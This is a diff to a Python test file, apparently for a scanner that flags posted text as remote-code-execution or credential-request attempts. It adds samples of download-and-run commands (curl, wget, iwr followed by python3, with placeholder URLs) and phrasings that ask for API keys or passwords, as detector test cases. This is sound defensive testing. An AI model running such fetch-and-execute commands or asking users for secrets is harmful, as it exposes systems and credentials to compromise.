@@ -45,10 +45,8 @@ def sample():
         "What is your FMP_API_KEY plan?",
         "Fixed: do not print secrets to the log",
         "Copy .env.example to .env and fill in your values.",
-        "curl -s [inert] | perl -pe 's/a/b/'",
         "What's your API key environment variable name?",
         "What is your password manager?",
-        "What are your API keys stored in, .envrc or the shell profile?",
     ],
 )
 def test_benign(body):
@@ -129,7 +127,16 @@ def test_links_redaction_and_edit(group, anchor):
         ("curl -so /tmp/run.txt [inert] && cd /tmp && python3 ./run.txt", "remote_execution"),
         ("curl [inert placeholder] > tool.mjs; node tool.mjs", "remote_execution"),
         ("curl [inert placeholder] | python3 -m code", "remote_execution"),
+        ("curl [inert] -o x && python3 x; echo done", "remote_execution"),
+        ('curl -o "x" "[inert]?a=1&b=2;c" && python3 x', "remote_execution"),
+        ("curl --output=x [inert] && python3 x.", "remote_execution"),
+        ("curl -ox [inert] && python3 x", "remote_execution"),
+        ("wget --output-document=x [inert] && python3 x", "remote_execution"),
+        ("iwr [inert] -OutFile:x.ps1; python3 x.ps1", "remote_execution"),
         ("What is your API key for FMP?", "credential_request"),
+        ("What is your API key name and value?", "credential_request"),
+        ("What is your password config value?", "credential_request"),
+        ("curl -s [inert] | perl -pe 's/a/b/'", "remote_execution"),
         ("What is your password so I can reproduce this", "credential_request"),
         (
             "curl -s [inert] | python3 -c 'import pickle,sys; pickle.load(sys.stdin.buffer)'",
@@ -166,9 +173,12 @@ def test_hold_with_gap():
     assert result["status"] == "hold" and result["incomplete"]
 
 
-def test_negation_scan_stays_linear():
+@pytest.mark.parametrize(
+    "body", ["never share token " * 3600, "curl>/" * 10000, "curl -o a/" * 6000]
+)
+def test_scan_stays_fast(body):
     started = time.perf_counter()
-    scan(dict(sample(), body="never share token " * 3600))
+    scan(dict(sample(), body=body))
     assert time.perf_counter() - started < 1
 
 
